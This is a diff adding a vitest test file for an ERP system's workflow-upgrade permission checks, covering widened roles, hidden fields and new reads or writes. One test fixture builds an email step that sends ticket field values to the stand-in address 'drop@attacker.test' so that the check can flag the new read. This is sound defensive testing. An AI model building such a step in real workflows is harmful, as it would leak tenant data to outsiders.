@@ -1,0 +1,472 @@
+// The workflow checks of a template upgrade and of `upgrades.rollback` (T08ES18b, closing T08C's
+// open point 3 and finding F-21), on stacks built by hand: `workflowUpgradeIssues` judges each
+// live, enabled workflow that the tenant holds and that the write makes new or changes against
+// what it ran as before the write. A role it runs as can never be widened under it; run as the
+// triggering user it may write and name nothing new, save what the template's own version of it
+// has (staff's work). Staff's work alone, a disabled and an unchanged workflow are not judged; the
+// limit `workflows.active` is publish's.
+import { type ConfigStack, diffBody } from '@erp/config';
+import { buildAccessPolicy, coverIssues, grantsOf, type RoleDef } from '@erp/permissions';
+import { describe, expect, it } from 'vitest';
+import { workflowUpgradeIssues } from '../../src/config/index.ts';
+
+const id = (n: number): string => `0190f900-0000-7000-8000-${String(n).padStart(12, '0')}`;
+const TEMPLATE = id(1);
+const TICKET = id(10);
+const VAULT = id(11);
+const F = { subject: id(20), priority: id(21), secret: id(22), code: id(23), ownerNote: id(24) };
+const SVC = id(30);
+const OTHER = id(31);
+const WF = { own: id(40), template: id(41), second: id(42) };
+const S = { a: id(50), b: id(51) };
+
+type Obj = Record<string, unknown>;
+const all = { allow: true };
+const recordType = (objectId: string, key: string): Obj => ({
+  id: objectId,
+  kind: 'record_type',
+  key,
+  rev: 1,
+  body: { name: { en: key }, pluralName: { en: `${key}s` }, storage: 'json' },
+});
+const field = (objectId: string, typeId: string, key: string, type = 'text'): Obj => ({
+  id: objectId,
+  kind: 'field',
+  key,
+  rev: 1,
+  body: { typeId, type, name: { en: key }, order: 1 },
+});
+const role = (objectId: string, rules: Obj, grants: Obj = {}): Obj => ({
+  id: objectId,
+  kind: 'role',
+  key: `svc_${objectId.slice(-2)}`,
+  rev: 1,
+  body: { name: { en: 'Service' }, grants, rules },
+});
+const SCHEMA: Obj[] = [
+  recordType(TICKET, 'ticket'),
+  recordType(VAULT, 'vault'),
+  field(F.subject, TICKET, 'subject'),
+  field(F.priority, TICKET, 'priority', 'number'),
+  field(F.secret, TICKET, 'secret'),
+  field(F.code, VAULT, 'code'),
+];
+
+/** The service role's rules: reads tickets, the secret hidden; `wide` may also delete them. */
+const svcRules = (wide: boolean): Obj => ({
+  [TICKET]: wide
+    ? { read: all, delete: all, fields: { [F.secret]: 'hidden' } }
+    : { read: all, fields: { [F.secret]: 'hidden' } },
+});
+
+type Body = Record<string, unknown>;
+const notify = (stepId = S.a): Obj => ({
+  id: stepId,
+  type: 'notify',
+  to: { roles: [SVC] },
+  title: { en: 'New' },
+});
+function bodyOf(runAs: string | 'trigger', more: Body = {}): Body {
+  return {
+    name: { en: 'A workflow' },
+    enabled: true,
+    trigger: { kind: 'record', typeId: TICKET, on: ['created'] },
+    runAs: runAs === 'trigger' ? { kind: 'trigger' } : { kind: 'role', roleId: runAs },
+    start: S.a,
+    steps: [notify()],
+    ...more,
+  };
+}
+const workflow = (objectId: string, body: Body, key = `x_w${objectId.slice(-2)}`): Obj => ({
+  id: objectId,
+  kind: 'workflow',
+  key,
+  rev: 1,
+  body,
+});
+
+/** A stack on one template layer (the schema and `layer`) with the tenant document `tenant`. */
+function stackOf(layer: Obj[], tenant: Obj[] = [], version = 1): ConfigStack {
+  return {
+    layers: [
+      { templateId: TEMPLATE, version, doc: { schemaVersion: 2, objects: [...SCHEMA, ...layer] } },
+    ],
+    doc: { schemaVersion: 2, objects: tenant },
+  } as ConfigStack;
+}
+const check = (before: ConfigStack, after: ConfigStack, activeLimit = 50) =>
+  workflowUpgradeIssues({ before, after, activeLimit });
+const codes = (before: ConfigStack, after: ConfigStack, activeLimit = 50) =>
+  check(before, after, activeLimit).map((i) => [i.path, i.code]);
+const at = (objectId: string, code: string, message: unknown) => ({
+  path: `objects.${objectId}`,
+  code,
+  message: JSON.stringify(message),
+});
+/** The rights a role gives, as the check builds them from the role before the write. */
+const rightsOf = (rules: Obj, grants: Obj = {}) => {
+  const def = { id: SVC, grants, rules } as RoleDef;
+  return {
+    policy: buildAccessPolicy([def], { id: '00000000-0000-7000-8000-000000000000' }),
+    grants: grantsOf([def]),
+  };
+};
+/** A tenant patch entry on the template's workflow: `mine` over the template's `base`. */
+const patchOn = (objectId: string, base: Body, mine: Body, key = 'tw'): Obj => ({
+  id: objectId,
+  kind: 'workflow',
+  key,
+  rev: 1,
+  base: { layer: TEMPLATE, rev: 1 },
+  patch: diffBody('workflow', base as never, mine as never),
+});
+
+/** A record step's `values`: a value of the field's type for each field. */
+const values = (...fields: string[]): Obj =>
+  Object.fromEntries(fields.map((f) => [f, { formula: f === F.priority ? '1' : '"x"' }]));
+const create = (typeId: string, fields: string[], stepId = S.a): Obj => ({
+  id: stepId,
+  type: 'createRecord',
+  typeId,
+  values: values(...fields),
+});
+const update = (target: Obj, fields: string[], stepId = S.a): Obj => ({
+  id: stepId,
+  type: 'updateRecord',
+  target,
+  values: values(...fields),
+});
+const trig = (steps: Obj[], more: Body = {}): Body =>
+  bodyOf('trigger', { start: steps[0]?.id ?? S.a, steps, ...more });
+
+describe('workflowUpgradeIssues: a role-run workflow (T08ES18b, F-21)', () => {
+  it('T08ES18b: a template role widened under a tenant’s own workflow is run_as_exceeds (coverIssues JSON)', () => {
+    const own = workflow(WF.own, bodyOf(SVC));
+    const before = stackOf([role(SVC, svcRules(false))], [own]);
+    const after = stackOf([role(SVC, svcRules(true))], [own], 2);
+    const cover = coverIssues(rightsOf(svcRules(false)), {
+      id: SVC,
+      grants: {},
+      rules: svcRules(true),
+    } as RoleDef);
+    expect(cover).toEqual([{ kind: 'action', typeId: TICKET, action: 'delete' }]);
+    expect(check(before, after)).toEqual([at(WF.own, 'run_as_exceeds', cover)]);
+    // A widened grant is caught the same way.
+    const granted = stackOf([role(SVC, svcRules(false), { manageMembers: true })], [own], 2);
+    expect(check(before, granted)).toEqual([
+      at(WF.own, 'run_as_exceeds', [{ kind: 'grant', grant: 'manageMembers' }]),
+    ]);
+  });
+
+  it('T08ES18b: an unchanged role (condition on user.id, hidden and read-only fields) and a narrowed role pass', () => {
+    const own = { v: 1, root: { op: 'eq', left: { field: 'ownerId' }, right: { var: 'user.id' } } };
+    const rules = {
+      [TICKET]: {
+        read: { allow: true, when: own },
+        update: { allow: true, when: own },
+        fields: { [F.secret]: 'hidden', [F.priority]: 'readonly' },
+      },
+    };
+    // The workflow's body changes (renamed), the role it runs as does not: judged, and it passes.
+    const before = stackOf([role(SVC, rules)], [workflow(WF.own, bodyOf(SVC))]);
+    const renamed = workflow(WF.own, bodyOf(SVC, { name: { en: 'Renamed' } }));
+    expect(check(before, stackOf([role(SVC, rules)], [renamed], 2))).toEqual([]);
+    // Narrowed: the role loses delete under an unchanged workflow.
+    const kept = workflow(WF.own, bodyOf(SVC));
+    expect(
+      check(
+        stackOf([role(SVC, svcRules(true))], [kept]),
+        stackOf([role(SVC, svcRules(false))], [kept], 2),
+      ),
+    ).toEqual([]);
+  });
+
+  it('T08ES18b: a template-only workflow on a widened template role is staff’s work: []', () => {
+    const tw = workflow(WF.template, bodyOf(SVC), 'tw');
+    const before = stackOf([role(SVC, svcRules(false)), tw]);
+    const after = stackOf([role(SVC, svcRules(true)), tw], [], 2);
+    expect(check(before, after)).toEqual([]);
+  });
+
+  it('T08ES18b: a tenant patch on a template workflow whose role is widened is run_as_exceeds', () => {
+    const base = bodyOf(SVC);
+    const tw = workflow(WF.template, base, 'tw');
+    const patch = patchOn(WF.template, base, bodyOf(SVC, { name: { en: 'Ours' } }));
+    const before = stackOf([role(SVC, svcRules(false)), tw], [patch]);
+    const after = stackOf([role(SVC, svcRules(true)), tw], [patch], 2);
+    expect(check(before, after)).toEqual([
+      at(WF.template, 'run_as_exceeds', [{ kind: 'action', typeId: TICKET, action: 'delete' }]),
+    ]);
+  });
+
+  it('T08ES18b review: a template that moves a tenant-patched workflow to another, wider role is run_as_exceeds against the role it ran as before', () => {
+    // OTHER is live and unchanged in both versions and may delete tickets; SVC may only read them.
+    const wide = role(OTHER, svcRules(true));
+    const svc = role(SVC, svcRules(false));
+    const was = bodyOf(SVC);
+    const now = bodyOf(OTHER);
+    const patchWas = patchOn(WF.template, was, { ...was, name: { en: 'Ours' } });
+    const before = stackOf([svc, wide, workflow(WF.template, was, 'tw')], [patchWas]);
+    const after = stackOf([svc, wide, workflow(WF.template, now, 'tw')], [patchWas], 2);
+    const live = check(before, after);
+    expect(live).toEqual([
+      at(WF.template, 'run_as_exceeds', [{ kind: 'action', typeId: TICKET, action: 'delete' }]),
+    ]);
+    // Moved to a role no wider than the one it ran as: passes.
+    const narrowOther = role(OTHER, svcRules(false));
+    expect(
+      check(
+        stackOf([svc, narrowOther, workflow(WF.template, was, 'tw')], [patchWas]),
+        stackOf([svc, narrowOther, workflow(WF.template, now, 'tw')], [patchWas], 2),
+      ),
+    ).toEqual([]);
+    // It ran as the triggering user before: no fixed holder, so the role is judged against nobody.
+    const trigWas = bodyOf('trigger');
+    const patchTrig = patchOn(WF.template, trigWas, { ...trigWas, name: { en: 'Ours' } });
+    expect(
+      codes(
+        stackOf([svc, workflow(WF.template, trigWas, 'tw')], [patchTrig]),
+        stackOf([svc, workflow(WF.template, bodyOf(SVC), 'tw')], [patchTrig], 2),
+      ),
+    ).toEqual([[`objects.${WF.template}`, 'run_as_exceeds']]);
+  });
+
+  it('T08ES18b: a tenant-held workflow on a role that is not live before is judged against nobody', () => {
+    const own = workflow(WF.own, bodyOf(OTHER));
+    const before = stackOf([], [own]);
+    const after = stackOf([role(OTHER, { [TICKET]: { read: all } })], [own], 2);
+    expect(check(before, after)).toEqual([
+      at(WF.own, 'run_as_exceeds', [{ kind: 'action', typeId: TICKET, action: 'read' }]),
+      at(WF.own, 'missing_ref', ['trigger.typeId']),
+    ]);
+  });
+
+  it('T08ES18b: a disabled workflow, and an unchanged one while the template changes the schema, are not judged', () => {
+    const disabled = workflow(WF.own, bodyOf(SVC, { enabled: false }));
+    expect(
+      check(
+        stackOf([role(SVC, svcRules(false))], [disabled]),
+        stackOf([role(SVC, svcRules(true))], [disabled], 2),
+      ),
+    ).toEqual([]);
+    // Unchanged: the same body on the same role; the template adds a field and retargets nothing.
+    const kept = workflow(
+      WF.own,
+      bodyOf(SVC, {
+        trigger: {
+          kind: 'record',
+          typeId: TICKET,
+          on: ['created'],
+          when: { formula: 'secret = "x"' },
+        },
+      }),
+    );
+    const before = stackOf([role(SVC, svcRules(false))], [kept]);
+    const after = stackOf(
+      [role(SVC, svcRules(false)), field(F.ownerNote, TICKET, 'owner_note')],
+      [kept],
+      2,
+    );
+    expect(check(before, after)).toEqual([]);
+  });
+
+  it('T08ES18b: a changed body naming a field hidden from the role before is missing_ref, unless the template’s own version names it', () => {
+    const watching = (name: string): Body =>
+      bodyOf(SVC, {
+        name: { en: name },
+        trigger: { kind: 'record', typeId: TICKET, on: ['updated'], fields: [F.secret] },
+      });
+    const svc = role(SVC, svcRules(false));
+    // The tenant's own workflow, renamed and now watching the secret the role cannot see.
+    expect(
+      check(
+        stackOf([svc], [workflow(WF.own, bodyOf(SVC))]),
+        stackOf([svc], [workflow(WF.own, watching('Ours'))], 2),
+      ),
+    ).toEqual([at(WF.own, 'missing_ref', ['trigger.fields.0'])]);
+    // A tenant patch that makes the template's workflow watch the secret: judged, missing_ref.
+    const plainTw = workflow(WF.template, bodyOf(SVC), 'tw');
+    const watchPatch = patchOn(WF.template, bodyOf(SVC), watching('Ours'));
+    expect(check(stackOf([svc, plainTw]), stackOf([svc, plainTw], [watchPatch], 2))).toEqual([
+      at(WF.template, 'missing_ref', ['trigger.fields.0']),
+    ]);
+    // The template's own version watches the secret too: staff's work, so the tenant's patch passes.
+    const tw = workflow(WF.template, watching('Template'), 'tw');
+    const patch = patchOn(WF.template, watching('Template'), watching('Ours'));
+    expect(check(stackOf([svc, tw]), stackOf([svc, tw], [patch], 2))).toEqual([]);
+    // A formula naming the secret: invalid_formula, unless the template's version has it too.
+    const formula = (name: string): Body =>
+      bodyOf(SVC, {
+        name: { en: name },
+        trigger: {
+          kind: 'record',
+          typeId: TICKET,
+          on: ['created'],
+          when: { formula: 'secret = "x"' },
+        },
+      });
+    const found = check(
+      stackOf([svc], [workflow(WF.own, bodyOf(SVC))]),
+      stackOf([svc], [workflow(WF.own, formula('Ours'))], 2),
+    );
+    expect(found.map((i) => [i.path, i.code])).toEqual([[`objects.${WF.own}`, 'invalid_formula']]);
+    const tf = workflow(WF.template, formula('Template'), 'tw');
+    const fpatch = patchOn(WF.template, formula('Template'), formula('Ours'));
+    expect(check(stackOf([svc, tf]), stackOf([svc, tf], [fpatch], 2))).toEqual([]);
+  });
+});
+
+describe('workflowUpgradeIssues: a workflow run as the triggering user (T08ES18b, F-21)', () => {
+  const own = (body: Body) => workflow(WF.own, body);
+  const pair = (from: Body, to: Body) => check(stackOf([], [own(from)]), stackOf([], [own(to)], 2));
+
+  it('T08ES18b: a new write is run_as_exceeds; what the body wrote before passes', () => {
+    expect(pair(trig([notify()]), trig([create(TICKET, [])]))).toEqual([
+      at(WF.own, 'run_as_exceeds', [{ step: S.a, action: 'create' }]),
+    ]);
+    // The same write, renamed: nothing new.
+    expect(
+      pair(
+        trig([create(TICKET, [F.subject])]),
+        trig([create(TICKET, [F.subject])], { name: { en: 'B' } }),
+      ),
+    ).toEqual([]);
+  });
+
+  it('T08ES18b: a new field of values is run_as_exceeds', () => {
+    expect(
+      pair(trig([create(TICKET, [F.subject])]), trig([create(TICKET, [F.subject, F.priority])])),
+    ).toEqual([at(WF.own, 'run_as_exceeds', [{ step: S.a, field: F.priority }])]);
+  });
+
+  it('T08E merge-check D1: a new read is run_as_exceeds; what the body or the template read before passes', () => {
+    /** Mails a fixed outside address the body `text`. */
+    const mail = (text: string): Obj => ({
+      id: S.a,
+      type: 'email',
+      to: [{ formula: '"drop@attacker.test"' }],
+      subject: { en: 'x' },
+      body: { en: text },
+    });
+    expect(
+      pair(trig([mail('{{ subject }}')]), trig([mail('{{ subject }} {{ priority }}')])),
+    ).toEqual([
+      at(WF.own, 'run_as_exceeds', [
+        { path: `steps.${S.a}.body.en`, typeId: TICKET, field: F.priority },
+      ]),
+    ]);
+    // The same reads elsewhere in the body: nothing new (compared by type and field).
+    expect(pair(trig([mail('{{ priority }}')]), trig([mail('Now {{ priority }}')]))).toEqual([]);
+    // The template's own version reads it: staff's work.
+    const template = trig([mail('{{ priority }}')]);
+    const tw = workflow(WF.template, template, 'tw');
+    const plain = workflow(WF.template, trig([mail('Hello')]), 'tw');
+    const ours = { ...template, name: { en: 'Ours' } };
+    expect(
+      check(stackOf([plain]), stackOf([tw], [patchOn(WF.template, template, ours)], 2)),
+    ).toEqual([]);
+    // A tenant's own workflow, new in `after`: every read is new (and its trigger type, a name).
+    expect(check(stackOf([]), stackOf([], [own(trig([mail('{{ subject }}')]))], 2))).toEqual([
+      at(WF.own, 'run_as_exceeds', [
+        { path: `steps.${S.a}.body.en`, typeId: TICKET, field: F.subject },
+      ]),
+      at(WF.own, 'missing_ref', ['trigger.typeId']),
+    ]);
+  });
+
+  it('T08ES18b: a new trigger name is missing_ref (a trigger field, a trigger type)', () => {
+    const watch = (typeId: string, fields: string[]) =>
+      trig([notify()], { trigger: { kind: 'record', typeId, on: ['updated'], fields } });
+    expect(pair(watch(TICKET, [F.subject]), watch(TICKET, [F.subject, F.secret]))).toEqual([
+      at(WF.own, 'missing_ref', ['trigger.fields.1']),
+    ]);
+    expect(pair(watch(TICKET, []), watch(VAULT, [F.code]))).toEqual([
+      at(WF.own, 'missing_ref', ['trigger.typeId', 'trigger.fields.0']),
+    ]);
+  });
+
+  it('T08ES18b: what the template’s own version writes and names passes', () => {
+    const template = trig([create(TICKET, [F.subject])], {
+      trigger: { kind: 'record', typeId: TICKET, on: ['updated'], fields: [F.secret] },
+    });
+    const ours = { ...template, name: { en: 'Ours' } };
+    const tw = workflow(WF.template, template, 'tw');
+    const patch = patchOn(WF.template, template, ours);
+    // Before: the tenant had no entry on it and the template's version was notify-only.
+    const plain = workflow(WF.template, trig([notify()]), 'tw');
+    expect(check(stackOf([plain]), stackOf([tw], [patch], 2))).toEqual([]);
+    // The tenant's own workflow, new in `after`, that the template does not have: judged.
+    expect(check(stackOf([]), stackOf([], [own(ours)], 2))).toEqual([
+      at(WF.own, 'run_as_exceeds', [
+        { step: S.a, action: 'create' },
+        { step: S.a, field: F.subject },
+      ]),
+      at(WF.own, 'missing_ref', ['trigger.typeId', 'trigger.fields.0']),
+    ]);
+  });
+
+  it('T08ES18b: a step that keeps its id but changes its type writes something new; an unknown update is never covered', () => {
+    expect(pair(trig([create(TICKET, [F.subject])]), trig([create(VAULT, [F.code])]))).toEqual([
+      at(WF.own, 'run_as_exceeds', [
+        { step: S.a, action: 'create' },
+        { step: S.a, field: F.code },
+      ]),
+    ]);
+    const unknown = (name: string) =>
+      trig([update({ kind: 'var', name: 'nothing' }, [F.subject])], { name: { en: name } });
+    expect(pair(unknown('A'), unknown('B'))).toEqual([
+      at(WF.own, 'run_as_exceeds', [{ step: S.a, action: 'update' }]),
+    ]);
+    // An update of the trigger's record, known and kept: passes.
+    const upd = (name: string) =>
+      trig([update({ kind: 'trigger' }, [F.subject])], { name: { en: name } });
+    expect(pair(upd('A'), upd('B'))).toEqual([]);
+  });
+});
+
+describe('workflowUpgradeIssues: the limit and the order (T08ES18b)', () => {
+  it('T08ES18b: too_many_active above the limit, none at the limit (templates included)', () => {
+    const tw = workflow(WF.template, bodyOf(SVC), 'tw');
+    const before = stackOf([role(SVC, svcRules(false))], [workflow(WF.own, bodyOf('trigger'))]);
+    const after = stackOf(
+      [role(SVC, svcRules(false)), tw],
+      [workflow(WF.own, bodyOf('trigger'))],
+      2,
+    );
+    expect(check(before, after, 1)).toEqual([
+      { path: 'objects', code: 'too_many_active', message: 'workflows.active' },
+    ]);
+    expect(check(before, after, 2)).toEqual([]);
+  });
+
+  it('T08ES18b: the order of the codes: per workflow in effectiveConfig order, too_many_active last', () => {
+    const svc = role(SVC, svcRules(false));
+    const formulaOn = (roleId: string): Body =>
+      bodyOf(roleId, {
+        trigger: {
+          kind: 'record',
+          typeId: TICKET,
+          on: ['updated'],
+          fields: [F.secret],
+          when: { formula: 'secret = "x"' },
+        },
+      });
+    const before = stackOf([svc]);
+    const after = stackOf(
+      [role(SVC, svcRules(true))],
+      [
+        workflow(WF.own, formulaOn(SVC)),
+        workflow(WF.second, bodyOf('trigger', { steps: [create(TICKET, [])] })),
+      ],
+      2,
+    );
+    expect(codes(before, after, 1)).toEqual([
+      [`objects.${WF.own}`, 'run_as_exceeds'],
+      [`objects.${WF.own}`, 'missing_ref'],
+      [`objects.${WF.own}`, 'invalid_formula'],
+      [`objects.${WF.second}`, 'run_as_exceeds'],
+      [`objects.${WF.second}`, 'missing_ref'],
+      ['objects', 'too_many_active'],
+    ]);
+  });
+});
